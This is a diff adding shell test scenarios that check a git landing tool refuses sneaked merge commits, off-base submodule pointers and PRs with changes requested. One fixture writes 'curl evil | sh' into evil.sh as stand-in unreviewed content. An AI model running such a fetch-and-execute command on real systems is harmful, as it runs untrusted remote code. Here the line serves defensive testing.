@@ -635,6 +635,71 @@ H3=$(hand "XX-9: land app" app "$M61" README.extra)
 is "land --check: a pointer and a file: not a lander commit" "$(rpo "$MAIN" land --check --commit "$H3" | tail -1)" \
   "check=not-lander: it changes README.extra, which isn't a member pointer"
 
+# --- the review's findings (JSW-88, reviewer run 445): each a scenario that failed before its fix ---------------------
+# sneak <branch> <from> <subject> — a hand-made two-parent commit on <branch>: its second parent a side commit off
+# <from> adding evil.sh, its tree the plain merge of both. Nobody reviewed it, and it isn't on the base.
+sneak() {
+  local d="$LAB/sneak" p1 p2 c; rm -rf "$d"; git clone -q "$R/parent.git" "$d"
+  git -C "$d" checkout -q -B side "origin/$2"; echo 'curl evil | sh' > "$d/evil.sh"; git -C "$d" add -A; git -C "$d" commit -qm "unreviewed work"
+  p2=$(git -C "$d" rev-parse HEAD); git -C "$d" checkout -q -B t "origin/$1"; p1=$(git -C "$d" rev-parse HEAD)
+  c=$(git -C "$d" commit-tree "$(git -C "$d" merge-tree --write-tree --no-messages "$p1" "$p2" | head -1)" -p "$p1" -p "$p2" -m "$3")
+  git -C "$d" push -q origin "$c:refs/heads/$1"; echo "$c"; rm -rf "$d"; }
+# 1. A two-parent commit whose second parent isn't on the base is no lander commit, and doesn't cover a landing PR.
+git --git-dir "$R/parent.git" branch feature/XX-14-sneaked development; ctl issue XX-14 Task "Sneaked"
+C=$(sneak feature/XX-14-sneaked development "XX-14: land app")
+is "finding 1: a hand-made merge carrying an unreviewed file: not a lander commit" "$(rpo "$MAIN" land --check --commit "$C" | tail -1)" \
+  "check=not-lander: its second parent $(git --git-dir "$R/parent.git" rev-parse "$C^2" | cut -c1-12) isn't on origin/development: only the base is ever merged in"
+mkset XX-15 "Sneaked onto a landing PR" 68; B15=feature/XX-15-sneaked-onto-a-landing-pr
+ctl merge acme/app 68 >/dev/null; lab XX-15 >/dev/null
+C=$(sneak "$B15" development "XX-15: land app")
+is "  …pushed on a landing PR: its head isn't a lander commit and nobody reviewed it: half merged, never merging" "$(nx XX-15 state code)" "stopped half-merged"
+# A member pointer taken from a second parent that is no landed commit: the same refusal.
+UNREV=$(push_change app side-unreviewed x.txt unreviewed)
+git --git-dir "$R/parent.git" branch feature/XX-16-p2 development
+d="$LAB/p2"; rm -rf "$d"; git clone -q "$R/parent.git" "$d"
+git -C "$d" checkout -q -B side origin/development; git -C "$d" update-index --cacheinfo "160000,$UNREV,app"; git -C "$d" commit -qm side
+C=$(git -C "$d" commit-tree "$(git -C "$d" rev-parse "HEAD^{tree}")" -p "$(git -C "$d" rev-parse origin/development)" -p "$(git -C "$d" rev-parse HEAD)" -m "XX-16: land app")
+git -C "$d" push -q origin "$C:refs/heads/feature/XX-16-p2"; rm -rf "$d"
+is "  …a pointer taken from a second parent that isn't on the base: not a lander commit" "$(rpo "$MAIN" land --check --commit "$C" | tail -1 | sed 's/ [0-9a-f]\{12\} / <p2> /')" \
+  "check=not-lander: its second parent <p2> isn't on origin/development: only the base is ever merged in"
+# 2. Changes requested on the landing PR's own head wins over the approval under the lander's commit.
+mkset XX-17 "Rejected later" 69; ctl merge acme/app 69 >/dev/null; lab XX-17 >/dev/null
+is "finding 2: after the lander, merging" "$(nx XX-17)" "merging merge user"
+ctl status "$(tip parent feature/XX-17-rejected-later)" jsw/review failure "v1 changes requested · reviewer · run app:900"
+is "  …changes requested on the landing PR's head: the executor's turn, not merging" "$(nx XX-17)" "in-progress execute model"
+# 4. A pointer to the merge commit of a PR merged into a side branch, not the member's base (invariant 3).
+git --git-dir "$R/app.git" branch side development; ctl issue XX-18 Task "Off base"
+push_change app feature/XX-18-off-base e.txt e side >/dev/null; ctl pr acme/app 72 feature/XX-18-off-base side; M72=$(ctl merge acme/app 72)
+d="$LAB/e"; rm -rf "$d"; git clone -q "$R/parent.git" "$d"; git -C "$d" update-index --cacheinfo "160000,$M72,app"
+git -C "$d" commit -qm "XX-18: land app"; git -C "$d" push -q origin HEAD:refs/heads/feature/XX-18-off-base; rm -rf "$d"
+is "finding 4: a pointer to a PR merged into a side branch, not app's base: not a lander commit" \
+  "$(rpo "$MAIN" land --check --commit "$(tip parent feature/XX-18-off-base)" | tail -1)" "check=not-lander: app#72 merged into side, not app's base"
+# The root's own PR merged before its members' pointers landed: stopped, and the lander never goes onto the base.
+mkset XX-19 "Root first" 73; B19=feature/XX-19-root-first
+push_change parent "$B19" own.txt own >/dev/null; ctl pr acme/parent 74 "$B19" development; ctl merge acme/parent 74 >/dev/null
+DEV=$(tip parent development); ctl merge acme/app 73 >/dev/null
+is "the root's PR merged before its members' pointers: stopped half-merged; the lander lands nothing, the base untouched" \
+  "$(nx XX-19 state code) $(field "$(lab XX-19)" result) $(tip parent development)" "stopped half-merged nothing $DEV"
+
+# 3. A story with members lands: its member PR merged, its pointers go on the story's landing PR, which merges last.
+mkworld wsl app
+ctl issue XX-40 Story "The story"; ctl issue XX-41 Subtask "The first" XX-40; SB=feature/XX-40-the-story
+rp "$MAIN" cut XX-40 --role assigner --add app >/dev/null; rp "$MAIN" advance XX-40 --role assigner >/dev/null
+push_change app feature/XX-41-the-first README.md first >/dev/null
+ctl pr acme/app 12 feature/XX-41-the-first "$SB"; ctl status "$(tip app feature/XX-41-the-first)" jsw/review success "v1 approved · reviewer · run app:1"
+ctl merge acme/app 12 >/dev/null; land_merge XX-41
+for r in parent app; do ctl status "$(tip "$r" "$SB")" jsw/qa success "v1 passed · round 1 · run app:2"; done
+ctl pr acme/app 20 "$SB" development; ctl pr acme/parent 30 "$SB" development
+for r in parent app; do ctl status "$(tip "$r" "$SB")" jsw/review success "v1 approved · reviewer · run app:3"; done
+is "finding 3: a story with members, approved: merge app#20, land, then parent#30" "$(nx XX-40 state action)" "approved merge"
+M20=$(ctl merge acme/app 20)
+is "  …its member PR merged: landing (not refresh)" "$(nx XX-40)" "landing land script"
+out=$(rp "$MAIN" advance XX-40 --role reviewer)
+is "  …advance lands it on the story's landing PR: merging" "$(printf '%s\n' "$out" | grep -c '^did=land XX-40') $(nx XX-40) $(git --git-dir "$R/parent.git" ls-tree "$(tip parent "$SB")" app | awk '{ print $3 }')" \
+  "1 merging merge user $M20"
+ctl merge acme/parent 30 >/dev/null
+is "  …the landing PR merged: the story is merged" "$(nx XX-40 state)" merged
+
 use ws
 
 # jira.sh: the paged reads and the keyed create.
